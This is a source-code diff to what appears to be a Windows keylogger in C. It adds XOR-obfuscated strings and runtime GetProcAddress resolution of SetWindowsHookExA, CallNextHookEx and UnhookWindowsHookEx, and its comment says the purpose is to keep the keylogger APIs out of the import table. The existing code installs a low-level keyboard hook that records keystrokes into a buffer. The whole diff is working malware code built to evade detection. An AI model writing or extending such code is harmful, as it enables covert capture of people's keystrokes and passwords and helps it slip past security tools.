@@ -52,6 +52,85 @@ static bool keylog_append(const char *token) {
 
 #include <windows.h>
 
+/* Resolved USER32 hook APIs (documented exception, like the keylog state):
+ * resolved via GetProcAddress so the keylogger APIs never appear in the
+ * import table. */
+typedef struct keylog_apis_s {
+    HHOOK (WINAPI *set_hook)(int, HOOKPROC, HINSTANCE, DWORD);
+    LRESULT (WINAPI *call_next)(HHOOK, int, WPARAM, LPARAM);
+    BOOL (WINAPI *unhook)(HHOOK);
+} keylog_apis_s;
+
+static const unsigned char KEYLOG_E_USER32[10] = {
+    0x2F, 0x29, 0x3F, 0x28, 0x69, 0x68, 0x74, 0x3E, 0x36, 0x36
+};
+
+static const unsigned char KEYLOG_E_SET_HOOK[17] = {
+    0x09, 0x3F, 0x2E, 0x0D, 0x33, 0x34, 0x3E, 0x35, 0x2D, 0x29, 0x12, 0x35,
+    0x35, 0x31, 0x1F, 0x22, 0x1B
+};
+
+static const unsigned char KEYLOG_E_CALL_NEXT[14] = {
+    0x19, 0x3B, 0x36, 0x36, 0x14, 0x3F, 0x22, 0x2E, 0x12, 0x35, 0x35, 0x31,
+    0x1F, 0x22
+};
+
+static const unsigned char KEYLOG_E_UNHOOK[19] = {
+    0x0F, 0x34, 0x32, 0x35, 0x35, 0x31, 0x0D, 0x33, 0x34, 0x3E, 0x35, 0x2D,
+    0x29, 0x12, 0x35, 0x35, 0x31, 0x1F, 0x22
+};
+
+static void keylog_decode(char *out, size_t out_len, const unsigned char *enc,
+                          size_t enc_len) {
+    size_t i = 0U;
+    for (; i < enc_len && i + 1U < out_len; i++) {
+        out[i] = (char)(enc[i] ^ 0x5A);
+    }
+    out[i] = '\0';
+}
+
+static void *keylog_resolve(const unsigned char *func_enc, size_t func_len) {
+    char module[16];
+    char func[32];
+    keylog_decode(module, sizeof(module), KEYLOG_E_USER32, sizeof(KEYLOG_E_USER32));
+    keylog_decode(func, sizeof(func), func_enc, func_len);
+
+    /* USER32 is no longer imported, so ensure it is loaded before resolving. */
+    HMODULE mod = GetModuleHandleA(module);
+    if (mod == NULL) {
+        mod = LoadLibraryA(module);
+    }
+    if (mod == NULL) {
+        return NULL;
+    }
+
+    union {
+        FARPROC proc;
+        void *ptr;
+    } u = {0};
+    u.proc = GetProcAddress(mod, func);
+    return u.ptr;
+}
+
+static void keylog_assign(void *slot, void *fn) {
+    memcpy(slot, &fn, sizeof(fn));
+}
+
+static keylog_apis_s *keylog_apis(void) {
+    static keylog_apis_s apis;
+    static bool resolved = false;
+    if (!resolved) {
+        keylog_assign(&apis.set_hook,
+                      keylog_resolve(KEYLOG_E_SET_HOOK, sizeof(KEYLOG_E_SET_HOOK)));
+        keylog_assign(&apis.call_next,
+                      keylog_resolve(KEYLOG_E_CALL_NEXT, sizeof(KEYLOG_E_CALL_NEXT)));
+        keylog_assign(&apis.unhook,
+                      keylog_resolve(KEYLOG_E_UNHOOK, sizeof(KEYLOG_E_UNHOOK)));
+        resolved = true;
+    }
+    return &apis;
+}
+
 static bool keylog_token_from_vk(DWORD vk_code, char *out, size_t out_len) {
     if (out == NULL || out_len == 0U) {
         return false;
@@ -84,11 +163,11 @@ static LRESULT CALLBACK keylog_windows_proc(int code, WPARAM wparam, LPARAM lpar
         }
     }
 
-    return CallNextHookEx(NULL, code, wparam, lparam);
+    return keylog_apis()->call_next(NULL, code, wparam, lparam);
 }
 
 static const char *keylog_start_windows(uint32_t duration_seconds) {
-    HHOOK hook = SetWindowsHookEx(WH_KEYBOARD_LL, keylog_windows_proc, NULL, 0);
+    HHOOK hook = keylog_apis()->set_hook(WH_KEYBOARD_LL, keylog_windows_proc, NULL, 0);
     if (hook == NULL) {
         return "[keylog: SetWindowsHookEx failed]";
     }
@@ -104,7 +183,7 @@ static const char *keylog_start_windows(uint32_t duration_seconds) {
         Sleep((DWORD)KEYLOG_SLEEP_MS);
     }
 
-    (void)UnhookWindowsHookEx(hook);
+    (void)keylog_apis()->unhook(hook);
     return s_keylog_state.buffer;
 }
 
